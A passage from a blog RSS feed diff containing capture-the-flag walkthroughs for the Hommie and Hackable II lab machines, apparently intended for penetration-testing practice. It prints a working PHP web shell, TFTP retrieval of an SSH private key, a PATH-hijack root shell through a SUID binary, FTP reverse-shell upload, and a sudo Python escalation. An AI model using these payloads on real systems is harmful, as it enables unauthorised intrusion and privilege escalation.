+<p>Opening the file revealed a message addressed to <strong>Alexia</strong> from <strong>Nobody</strong>. Since the web server displayed the same page, it appeared that <code>.web</code> was being used as the web root.</p>
+<hr>
+<h3 id="http">HTTP</h3>
+<p>Browsing to port 80 confirmed that the website served the same page found inside the <code>.web</code> directory.</p>
+<p><img alt="HTTP page" loading="lazy" src="/images/hmv/hommie/http.png"></p>
+<p>The <code>.web</code> directory also appeared to have weak write permissions, so I tested whether uploads were allowed.</p>
+<p>Uploading a file succeeded.</p>
+<p><img alt="Upload success" loading="lazy" src="/images/hmv/hommie/dot_web_perm.png"></p>
+<p>This suggested that a PHP web shell might provide code execution.</p>
+<hr>
+<h3 id="attempting-remote-code-execution">Attempting Remote Code Execution</h3>
+<p>I first uploaded the PentestMonkey PHP reverse shell. Instead of executing it, the server simply downloaded the file.</p>
+<p><img alt="Reverse shell download" loading="lazy" src="/images/hmv/hommie/no_rev.png"></p>
+<p>Thinking the issue might be related to the payload size, I uploaded a minimal PHP web shell.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-php" data-lang="php"><span style="display:flex;"><span><span style="color:#f92672">&lt;</span><span style="color:#a6e22e">html</span><span style="color:#f92672">&gt;</span>
+</span></span><span style="display:flex;"><span><span style="color:#f92672">&lt;</span><span style="color:#a6e22e">body</span><span style="color:#f92672">&gt;</span>
+</span></span><span style="display:flex;"><span><span style="color:#f92672">&lt;</span><span style="color:#a6e22e">form</span> <span style="color:#a6e22e">method</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;GET&#34;</span> <span style="color:#a6e22e">name</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;&lt;?php echo basename(</span><span style="color:#e6db74">$_SERVER[&#39;PHP_SELF&#39;]</span><span style="color:#e6db74">); ?&gt;&#34;</span><span style="color:#f92672">&gt;</span>
+</span></span><span style="display:flex;"><span><span style="color:#f92672">&lt;</span><span style="color:#a6e22e">input</span> <span style="color:#a6e22e">type</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;TEXT&#34;</span> <span style="color:#a6e22e">name</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;cmd&#34;</span> <span style="color:#a6e22e">id</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;cmd&#34;</span> <span style="color:#a6e22e">size</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;80&#34;</span><span style="color:#f92672">&gt;</span>
+</span></span><span style="display:flex;"><span><span style="color:#f92672">&lt;</span><span style="color:#a6e22e">input</span> <span style="color:#a6e22e">type</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;SUBMIT&#34;</span> <span style="color:#a6e22e">value</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;Execute&#34;</span><span style="color:#f92672">&gt;</span>
+</span></span><span style="display:flex;"><span><span style="color:#f92672">&lt;/</span><span style="color:#a6e22e">form</span><span style="color:#f92672">&gt;</span>
+</span></span><span style="display:flex;"><span><span style="color:#f92672">&lt;</span><span style="color:#a6e22e">pre</span><span style="color:#f92672">&gt;</span>
+</span></span><span style="display:flex;"><span><span style="color:#f92672">&lt;?</span><span style="color:#a6e22e">php</span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">if</span>(<span style="color:#a6e22e">isset</span>($_GET[<span style="color:#e6db74">&#39;cmd&#39;</span>]))
+</span></span><span style="display:flex;"><span>{
+</span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">system</span>($_GET[<span style="color:#e6db74">&#39;cmd&#39;</span>]);
+</span></span><span style="display:flex;"><span>}
+</span></span><span style="display:flex;"><span><span style="color:#75715e">?&gt;</span><span style="color:#960050;background-color:#1e0010">
+</span></span></span><span style="display:flex;"><span><span style="color:#960050;background-color:#1e0010">&lt;/pre&gt;
+</span></span></span><span style="display:flex;"><span><span style="color:#960050;background-color:#1e0010">&lt;/body&gt;
+</span></span></span><span style="display:flex;"><span><span style="color:#960050;background-color:#1e0010">&lt;script&gt;document.getElementById(&#34;cmd&#34;).focus();&lt;/script&gt;
+</span></span></span><span style="display:flex;"><span><span style="color:#960050;background-color:#1e0010">&lt;/html&gt;
+</span></span></span></code></pre></div><p>The upload appeared to succeed, and the page loaded in the browser, suggesting that the PHP file was being served.</p>
+<p><img alt="Web shell test" loading="lazy" src="/images/hmv/hommie/no_rev2.png"></p>
+<p>However, when supplying the <code>cmd</code> parameter, the PHP code was not executed. Instead, the page was treated as a static file, indicating that the server was not processing PHP.</p>
+<p><img alt="Parameter test" loading="lazy" src="/images/hmv/hommie/no_rev2_param.png"></p>
+<p>At this point it was clear that, although uploading PHP files was possible, the web server was configured to serve them as static content rather than execute them.</p>
+<p>Since the TCP attack surface appeared exhausted, I expanded the enumeration to UDP.</p>
+<hr>
+<h3 id="udp-enumeration">UDP Enumeration</h3>
+<p>I performed a full UDP scan.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo nmap -sU -p- 10.10.10.38 -vv
+</span></span></code></pre></div><p>The scan revealed an exposed TFTP service.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT   STATE         SERVICE
+</span></span><span style="display:flex;"><span>68/udp open|filtered dhcpc
+</span></span><span style="display:flex;"><span>69/udp open|filtered tftp
+</span></span></code></pre></div><hr>
+<h3 id="tftp">TFTP</h3>
+<p>After connecting to the TFTP service, I attempted to retrieve SSH private keys.</p>
+<p>Trying the standard path failed.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>tftp&gt; get .ssh/id_rsa
+</span></span></code></pre></div><p>However, requesting <code>id_rsa</code> directly succeeded.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>tftp 10.10.10.38 <span style="color:#ae81ff">69</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>tftp&gt; get id_rsa
+</span></span><span style="display:flex;"><span>Received <span style="color:#ae81ff">1850</span> bytes in 0.0 seconds
+</span></span></code></pre></div><p><img alt="Recovered SSH key" loading="lazy" src="/images/hmv/hommie/id_rsa.png"></p>
+<p>The server was exposing a user&rsquo;s SSH private key through TFTP.</p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>After fixing the file permissions, I attempted SSH authentication as <strong>alexia</strong>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>chmod <span style="color:#ae81ff">600</span> id_rsa
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>ssh -i id_rsa alexia@10.10.10.38
+</span></span></code></pre></div><p>Authentication succeeded immediately.</p>
+<p><img alt="SSH login" loading="lazy" src="/images/hmv/hommie/ssh_alexia.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="alexia--root">Alexia → Root</h3>
+<p>The first thing I checked was whether the user had sudo or doas privileges.</p>
+<p>Neither utility was installed.</p>
+<p><img alt="No sudo or doas" loading="lazy" src="/images/hmv/hommie/no_sudo_doas.png"></p>
+<p>I continued manually enumerating the filesystem.</p>
+<p>While inspecting <code>/opt</code>, I found an interesting SUID binary called <code>showMetheKey</code>.</p>
+<p><img alt="SUID binary" loading="lazy" src="/images/hmv/hommie/opt_suid.png"></p>
+<p>Before executing it, I examined the binary with <code>strings</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>strings /opt/showMetheKey
+</span></span></code></pre></div><p>Among the output was the following command:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>cat $HOME/.ssh/id_rsa
+</span></span></code></pre></div><p><img alt="Strings output" loading="lazy" src="/images/hmv/hommie/strings.png"></p>
+<p>The binary invoked <code>cat</code> without using an absolute path, making it vulnerable to <strong>PATH hijacking</strong>.</p>
+<p>I created a malicious replacement for <code>cat</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>echo <span style="color:#e6db74">&#39;/bin/bash -p&#39;</span> &gt; cat
+</span></span><span style="display:flex;"><span>chmod +x cat
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>export PATH<span style="color:#f92672">=</span><span style="color:#66d9ef">$(</span>pwd<span style="color:#66d9ef">)</span>:$PATH
+</span></span></code></pre></div><p>Executing the SUID binary now resulted in a root shell.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>/opt/showMetheKey
+</span></span></code></pre></div><p><img alt="How To Exploit" loading="lazy" src="/images/hmv/hommie/exploit.png"></p>
+<p><img alt="Root shell" loading="lazy" src="/images/hmv/hommie/root_shell.png"></p>
+<hr>
+<h3 id="finding-the-root-flag">Finding the Root Flag</h3>
+<p>Inside the root directory I found a note instead of the flag.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>I dont remember where I stored root.txt !!!
+</span></span></code></pre></div><p><img alt="Fake root flag" loading="lazy" src="/images/hmv/hommie/fake_root_flag.png"></p>
+<p>Searching the filesystem located the real flag.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -type f -name root.txt 2&gt;/dev/null
+</span></span></code></pre></div><p><img alt="Real root flag" loading="lazy" src="/images/hmv/hommie/true_root_flag.png"></p>
+<hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:Imnotroot
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:Imnotbatman
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Hackable II - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/vulnhub/hackable2/</link>
       <pubDate>Mon, 27 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/vulnhub/hackable2/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.80.46.142&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.80.46.210&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, abuse anonymous FTP file uploads to gain initial access through a web-accessible upload directory, and escalate privileges by abusing a misconfigured &lt;code&gt;sudo&lt;/code&gt; rule allowing Python execution as root.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/vulnhub/hackable2/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.80.46.210 -- -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.80.46.210:21
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.80.46.210:22
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.80.46.210:80
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;A full Nmap scan was then performed.&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;nmap -sSCV -A -oN nmap/ports 10.80.46.210 -p21,22,80
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;21/tcp open  ftp     ProFTPD
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| ftp-anon: Anonymous FTP login allowed
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_-rw-r--r--   1 0 0 109 Nov 26 2020 CALL.html
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     OpenSSH 7.2p2 Ubuntu
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    Apache 2.4.18 (Ubuntu)
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only three services were exposed, making them the primary focus for enumeration.&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Hackable II VulnHub machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.80.46.142</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.80.46.210</code></li>
+</ul>
+<p>The objective was to enumerate the target, abuse anonymous FTP file uploads to gain initial access through a web-accessible upload directory, and escalate privileges by abusing a misconfigured <code>sudo</code> rule allowing Python execution as root.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/vulnhub/hackable2/vm.png"></p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.80.46.210 -- -A -oA nmap/rust
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Open 10.80.46.210:21
+</span></span><span style="display:flex;"><span>Open 10.80.46.210:22
+</span></span><span style="display:flex;"><span>Open 10.80.46.210:80
+</span></span></code></pre></div><p>A full Nmap scan was then performed.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -sSCV -A -oN nmap/ports 10.80.46.210 -p21,22,80
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT   STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>21/tcp open  ftp     ProFTPD
+</span></span><span style="display:flex;"><span>| ftp-anon: Anonymous FTP login allowed
+</span></span><span style="display:flex;"><span>|_-rw-r--r--   1 0 0 109 Nov 26 2020 CALL.html
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     OpenSSH 7.2p2 Ubuntu
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>80/tcp open  http    Apache 2.4.18 (Ubuntu)
+</span></span></code></pre></div><p>Only three services were exposed, making them the primary focus for enumeration.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="ftp">FTP</h3>
+<p>Anonymous FTP authentication was enabled.</p>
+<p><img alt="FTP Login" loading="lazy" src="/images/vulnhub/hackable2/ftp.png"></p>
+<p>Only a single file named <code>CALL.html</code> was present.</p>
+<p>Inspecting the file did not immediately reveal anything useful.</p>
+<p><img alt="CALL.html" loading="lazy" src="/images/vulnhub/hackable2/cat_ftp.png"></p>
+<p>While testing the FTP service, it was discovered that anonymous users could also upload files.</p>
+<p>At this point, I suspected the uploaded files might be served by the web server.</p>
+<hr>
+<h3 id="http">HTTP</h3>
+<p>Browsing to port <strong>80</strong> showed the default Apache page.</p>
+<p>Viewing the page source revealed a hidden hint encouraging directory brute forcing.</p>
+<p><img alt="HTTP Source" loading="lazy" src="/images/vulnhub/hackable2/http_src.png"></p>
+<hr>
+<h3 id="directory-enumeration">Directory Enumeration</h3>
+<p>To locate hidden directories, I used Feroxbuster.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>feroxbuster <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-u http://10.80.46.210 <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-w ~/wordlists/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-big.txt <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-x txt,html,js,php,png,jpg,jpeg,xml,sql
+</span></span></code></pre></div><p>The scan quickly identified a directory exposing uploaded FTP files.</p>
+<p><img alt="Directory Enumeration" loading="lazy" src="/images/vulnhub/hackable2/dir_brute.png"></p>
+<p>The previously uploaded test file (<code>CALL1.html</code>) was accessible through the browser, confirming that files uploaded via FTP were served directly by Apache.</p>
+<p><img alt="FTP WEB" loading="lazy" src="/images/vulnhub/hackable2/it_worked.png"></p>
+<p>This provided an ideal path for uploading a web shell.</p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>A reverse shell payload was uploaded through FTP and executed from the discovered web directory.</p>
+<p>The payload connected back successfully, resulting in a shell as:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>www-data
+</span></span></code></pre></div><p><img alt="Reverse Shell Upload" loading="lazy" src="/images/vulnhub/hackable2/upload_revshell.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="www-data--shrek">www-data → shrek</h3>
+<p>During local enumeration, I discovered a hidden file named:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>.runme.sh
+</span></span></code></pre></div><p><img alt="Found .runme.sh" loading="lazy" src="/images/vulnhub/hackable2/fnd_runme.png"></p>
+<p>Reading the file revealed what appeared to be credentials:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>cf4c2232354952690368f1b3dfdfb24d:onion
+</span></span></code></pre></div><p><img alt="Contents of .runme.sh" loading="lazy" src="/images/vulnhub/hackable2/cat_runme.png"></p>
+<p>Using these credentials allowed me to switch to the <code>shrek</code> user.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>shrek:onion
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>su shrek
+</span></span></code></pre></div><p><img alt="Switch to shrek" loading="lazy" src="/images/vulnhub/hackable2/brute_su_shrek.png"></p>
+<hr>
+<h3 id="shrek--root">shrek → root</h3>
+<p>The first step was checking sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>The output showed that <code>shrek</code> could execute <strong>Python 3.5</strong> as root without supplying a password.</p>
+<p>This is dangerous because Python can execute arbitrary operating system commands through the <code>os</code> module.</p>
+<p>The following commands were sufficient to obtain a root shell.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#f92672">import</span> os
+</span></span><span style="display:flex;"><span>os<span style="color:#f92672">.</span>system(<span style="color:#e6db74">&#34;/bin/bash&#34;</span>)
+</span></span></code></pre></div><p>Executing the payload resulted in a root shell.</p>
+<p><img alt="Root Shell" loading="lazy" src="/images/vulnhub/hackable2/su_root.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>shrek:onion
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<p>The root flag was successfully retrieved.</p>
+<p><img alt="Root Flag" loading="lazy" src="/images/vulnhub/hackable2/root_flag.png"></p>
+]]></content:encoded>
     </item>
-    
     <item>
       <title>Economists - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/economists/</link>
       <pubDate>Fri, 17 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/economists/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.26&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access by brute-forcing SSH credentials obtained during enumeration, and escalate privileges by abusing a misconfigured &lt;code&gt;sudo&lt;/code&gt; rule allowing execution of &lt;code&gt;systemctl&lt;/code&gt;.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/economists/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h2 id=&#34;rustscan&#34;&gt;RustScan&lt;/h2&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.26 -- -sC -sV -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h2 id=&#34;results&#34;&gt;Results&lt;/h2&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;21/tcp open  ftp     vsftpd 3.0.3
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| ftp-anon: Anonymous FTP login allowed (FTP code 230)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| -rw-rw-r--    Brochure-1.pdf
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| -rw-rw-r--    Brochure-2.pdf
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| -rw-rw-r--    Financial-infographics-poster.pdf
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| -rw-rw-r--    Gameboard-poster.pdf
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| -rw-rw-r--    Growth-timeline.pdf
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| -rw-rw-r--    Population-poster.pdf
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     OpenSSH 8.2p1 Ubuntu
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    Apache httpd 2.4.41
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;The target exposed three services:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Economists machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.10.10.26</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access by brute-forcing SSH credentials obtained during enumeration, and escalate privileges by abusing a misconfigured <code>sudo</code> rule allowing execution of <code>systemctl</code>.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/hmv/economists/vm.png"></p>
+<hr>
